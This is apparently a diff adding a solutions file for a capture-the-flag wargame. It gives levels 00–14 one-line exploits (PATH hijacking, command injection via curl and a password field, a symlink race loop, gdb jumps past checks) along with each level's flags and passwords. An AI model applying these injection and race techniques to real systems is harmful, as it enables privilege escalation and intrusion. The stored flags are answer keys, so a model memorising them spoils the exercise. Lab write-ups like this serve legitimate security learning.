@@ -1,0 +1,184 @@
+==============================================
+================LEVEL00=======================
+==============================================
+
+useful command :
+`find / -user flag00 2> /dev/null`
+
+flag00 = nottoohardhere
+level01 = x24ti5gi3x0ol2eh4esiuxias
+
+==============================================
+================LEVEL01=======================
+==============================================
+
+
+cat /etc/passwd | grep flag01
+42hDRfypTqqnw
+
+john 42hDRfypTqqnw -> abcdefg
+
+level02 : f2av5il02puano7naaf6adaaf
+
+==============================================
+================LEVEL02=======================
+==============================================
+
+wireshark after passwd :
+
+66 74 5f 77 61 6e 64 72 7f 7f 7f 4e 44 52 65 6c 7f 4c 30 4c 0d 
+
+0x7f = del so
+66745f77614e4452654c304c0d = ft_waNDReL0L
+
+flag level03 = kooda2puivaav1idi4f57q8iq
+
+==============================================
+================LEVEL03=======================
+==============================================
+
+
+export tmp -> path
+/tmp/echo = getflag
+
+level04 = qi0maab88jeaj46qoumi7maus
+
+==============================================
+================LEVEL04=======================
+==============================================
+
+curl localhost:4747/?x=\`getflag\`
+
+flag05 = ne2searoevaevoem4ov4ar8ap
+
+==============================================
+================LEVEL05=======================
+==============================================
+
+echo '/bin/sh -c getflag > /tmp/flag' > /opt/openarenaserver/flag
+
+flag06 = viuaaale9huek52boumoomioc
+
+==============================================
+================LEVEL06=======================
+==============================================
+
+echo '[x ${`getflag`}]' > /tmp/test
+
+flag07 = wiok45aaoguiboiki2tuin6ub
+
+
+
+==============================================
+================LEVEL07=======================
+==============================================
+
+export LOGNAME=\`getflag\`
+
+level08 = fiumuikeil55xe9cu4dood66h
+
+
+==============================================
+================LEVEL08=======================
+==============================================
+
+ln -s [PATH] /tmp/[other]
+
+flag08 = quif5eloekouj29ke0vouxean
+
+level09 = 25749xKZ8L7DkSCwJkT9dyv6f
+
+==============================================
+================LEVEL09=======================
+==============================================
+
+perl -0777 -ne '$d=$_; $d=~s/\n$//; for($i=0;$i<length($d);$i++){print chr((ord(substr($d,$i,1))-$i)&255)} print "\n"' token
+
+flag09 = f3iji1ju5yuevaus41q1afiuq
+
+level10 = s5cAJpM8ev6XHw998pRWG728z
+
+
+==============================================
+================LEVEL10=======================
+==============================================
+
+nc -lk 6969
+
+
+while true; do     ln -sf /tmp/fake /tmp/race;     ln -sf /home/user/level10/token /tmp/race; done
+
+while true; do     ./level10 /tmp/race 127.0.0.1; done
+
+flag10 = woupa2yuojeeaaed06riuj63c
+
+level11 : feulo4b72j7edeahuete3no7c
+
+
+
+==============================================
+================LEVEL11=======================
+==============================================
+
+
+Password: \"; getflag > /tmp/token; \"
+
+level12 = fa6v5ateaw21peobuub8ipe6s
+
+==============================================
+================LEVEL12=======================
+==============================================
+
+curl 'http://127.0.0.1:4646/?x="`/*/*/EX`"'
+
+/dev/shm/EX = getflag > /tmp/12
+
+level13 = g1qKMiRpXf53AWhDaU7FEkczr
+
+==============================================
+================LEVEL13=======================
+==============================================
+
+`s = "boe]!ai0FB@.:|L6l@A?>qJ}I"
+key = [ord(c) for c in "012345"]  # 48..53
+out = []
+for i,ch in enumerate(s):
+    k = key[i % 6]
+    c = ord(ch)
+    if i % 2 == 0:
+        c = 0x20 + ((c - 0x20 - k) % 95)
+    else:
+        c = 0x20 + ((c - 0x20 + k) % 95)
+    out.append(chr(c))
+print("".join(out))`
+
+
+level14 = 2A31L79asukciNyi8uppkEuSx
+
+==============================================
+================LEVEL13=======================
+==============================================
+
+0x8048de5:.a1 60 b0 04 08       .mov    eax,ds:0x804b060  ==> Last ft_des
+
+main = 0x08048946
+
+0x8048de5 - 0x08048946 = 1183
+
+(gdb) b *main+67
+Breakpoint 1 at 0x8048989
+(gdb) r
+Starting program: /bin/getflag 
+
+Breakpoint 1, 0x08048989 in main ()
+(gdb) ju *main+1183
+Continuing at 0x8048de5.
+7QiHafiNa3HVozsaXkawuYrTstxbpABHD8CPnHJ
+[Inferior 1 (process 21594) exited normally]
+(gdb) 
+The program is not being run.
+(gdb)
+
+
+
+FINISH = 7QiHafiNa3HVozsaXkawuYrTstxbpABHD8CPnHJ
